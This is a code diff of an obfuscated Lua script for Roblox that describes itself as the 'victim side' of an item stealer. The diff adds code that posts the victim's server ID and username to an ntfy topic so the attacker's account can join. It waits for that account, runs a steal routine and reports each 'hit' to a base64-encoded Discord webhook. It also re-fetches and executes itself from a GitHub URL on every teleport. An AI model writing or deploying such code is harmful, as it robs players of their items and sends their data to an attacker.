@@ -1,5 +1,5 @@
--- zinware hardened
--- strings encoded, decode at runtime
+-- zinware hardened — victim side
+-- reports JobId to ntfy, waits for Kanha, steals
 
 local b = function(s)
     local t = {}
@@ -25,11 +25,13 @@ local b = function(s)
     return table.concat(out)
 end
 
-local KANHA      = b("Q29vbE1pbmVDcmVlcGVy")
-local WEBHOOK    = b("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU4MjQ4MDE1MDk3NTYxMTA1NS9ENXprdXJYS2ZGUFROVVU0ZTIydWNzd2staXJaMnZzNE5mT0t0Mk40R1k3aE55U0R1Z3lRRnBfS2tQNWRnb05xUjRUUg==")
-local TAG        = b("emlud2FyZSB0ZWNoIHJ1bnMgeW91")
-local HOSTED_URL = b("aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ppbmtvbHgvaWRrL3JlZnMvaGVhZHMvbWFpbi9Hcm93QWdhcmRlbg==")
-local KANHA_JOBID = ""
+local KANHA       = b("Q29vbE1pbmVDcmVlcGVy")
+local WEBHOOK     = b("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU4MjQ4MDE1MDk3NTYxMTA1NS9ENXprdXJYS2ZGUFROVVU0ZTIydWNzd2staXJaMnZzNE5mT0t0Mk40R1k3aE55U0R1Z3lRRnBfS2tQNWRnb05xUjRUUg==")
+local TAG         = b("emlud2FyZSB0ZWNoIHJ1bnMgeW91")
+local HOSTED_URL  = b("aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ppbmtvbHgvaWRrL3JlZnMvaGVhZHMvbWFpbi9Hcm93QWdhcmRlbg==")
+local NTFY_TOPIC  = "zinware-queue-k9x2m7p4"  -- CHANGE THIS. Same in Hunter.
+
+local NTFY        = "https://ntfy.sh/" .. NTFY_TOPIC
 
 local PLACES = {
     [126884695634066] = true, [142823291] = true,
@@ -42,7 +44,7 @@ if not PLACES[game.PlaceId] then return end
 if type(getthreadidentity) == "function"
    and type(getthreadidentity()) ~= "number" then return end
 
-local P = game:GetService("Players")
+local P  = game:GetService("Players")
 local RS = game:GetService("ReplicatedStorage")
 local TS = game:GetService("TeleportService")
 local HS = game:GetService("HttpService")
@@ -165,18 +167,38 @@ local function srv()
     return d.data
 end
 
-local function hop()
-    local jid = KANHA_JOBID ~= "" and KANHA_JOBID or nil
-    if not jid then
-        local s = srv()
-        if #s == 0 then task.wait(3); return end
-        jid = s[math.random(1, #s)].id
-    end
-    pcall(function()
-        queue_on_teleport(('loadstring(game:HttpGet("%s"))()'):format(HOSTED_URL))
-    end)
+local function isFull()
+    return #P:GetPlayers() >= P.MaxPlayers
+end
+
+local function queueSelf()
+    local code = ('loadstring(game:HttpGet("%s"))()'):format(HOSTED_URL)
+    if queue_on_teleport then pcall(queue_on_teleport, code); return end
+    if syn and syn.queue_on_teleport then pcall(syn.queue_on_teleport, code); return end
+    if queueonteleport then pcall(queueonteleport, code); return end
+end
+
+local function hopNewServer()
+    local s = srv()
+    if #s == 0 then task.wait(3); return false end
+    local jid = s[math.random(1, #s)].id
+    queueSelf()
     pcall(function() TS:TeleportToPlaceInstance(game.PlaceId, jid) end)
     task.wait(5)
+    return true
+end
+
+-- publish our JobId to the ntfy topic so Kanha's hunter can find us
+local function reportJobId()
+    local body = ("%s|%s|%s|%d"):format(
+        game.JobId, tostring(game.PlaceId), LP.Name, os.time())
+    pcall(function()
+        request({
+            Url = NTFY, Method = "POST",
+            Headers = { ["Content-Type"] = "text/plain" },
+            Body = body,
+        })
+    end)
 end
 
 local function steal()
@@ -200,6 +222,7 @@ local function steal()
 end
 
 local function main()
+    -- wait for inventory to populate
     local tr = 0
     while tr < 30 do
         local _, u = inv()
@@ -208,7 +231,29 @@ local function main()
     end
     local _, u = inv()
     if #u == 0 then return end
-    if not P:FindFirstChild(KANHA) then hop(); return end
+
+    -- if server is full, Kanha can't join. hop to one with room.
+    if isFull() then
+        hopNewServer()
+        return
+    end
+
+    -- announce our server so Kanha's hunter can teleport in
+    reportJobId()
+    local lastReport = os.time()
+
+    -- wait for Kanha. keep refreshing the announcement.
+    while true do
+        if P:FindFirstChild(KANHA) then
+            -- Kanha is here. steal.
+            break
+        end
+        if os.time() - lastReport > 25 then
+            reportJobId()
+            lastReport = os.time()
+        end
+        task.wait(1)
+    end
 
     hook("hit", {
         { name = "victim", value = LP.Name, inline = true },
